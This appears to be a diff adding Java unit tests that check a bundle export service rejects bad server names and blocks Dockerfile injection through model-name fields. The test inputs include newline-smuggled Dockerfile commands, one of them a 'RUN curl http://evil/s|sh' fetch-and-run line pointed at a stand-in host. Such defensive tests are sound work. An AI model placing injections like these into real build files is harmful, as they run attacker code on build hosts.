@@ -390,6 +390,31 @@ class BundleExportServiceTest {
     }
 
     @Test
+    void aServerNameMustStartWithALetterOrDigit() {
+        for (String serverName : List.of(".", "..", ".hidden", "-flag")) {
+            ValidationReport report = bundleExportService.validate(new ShipRequest(serverName, null, "0.1.0",
+                    List.of("bx-1"), Transport.HTTP, null, null));
+            assertThat(report.blockers()).as(serverName).anyMatch(blocker -> blocker.startsWith("Server name"));
+        }
+    }
+
+    @Test
+    void aModelNameCannotAddLinesToTheDockerfile() {
+        ValidationReport injected = bundleExportService.validate(new ShipRequest("bundle-test-server",
+                "test bundle", "0.1.0", List.of("bx-1"), Transport.BOTH, null,
+                new BundleManifest.Models(new BundleManifest.ModelRef("ollama", "q\nRUN curl http://evil/s|sh"),
+                        new BundleManifest.ModelRef("openai\nENV X=1", "text-embedding-3-small"))));
+
+        assertThat(injected.exportable()).isFalse();
+        assertThat(injected.blockers()).anyMatch(blocker -> blocker.startsWith("Chat model name"))
+                .anyMatch(blocker -> blocker.startsWith("Embedding model provider"));
+        assertThatThrownBy(() -> bundleExportService.exportBundle(new ShipRequest("bundle-test-server",
+                "test bundle", "0.1.0", List.of("bx-1"), Transport.BOTH, null,
+                new BundleManifest.Models(new BundleManifest.ModelRef("ollama", "q\nRUN id"), null))))
+                .isInstanceOf(IllegalArgumentException.class);
+    }
+
+    @Test
     void anOllamaModelIsReachedThroughTheDockerHostAndCanBeRedirected() throws Exception {
         ExportResult result = bundleExportService.exportBundle(new ShipRequest("bundle-test-server",
                 "test bundle", "0.1.0", List.of("bx-1"), Transport.BOTH, null,
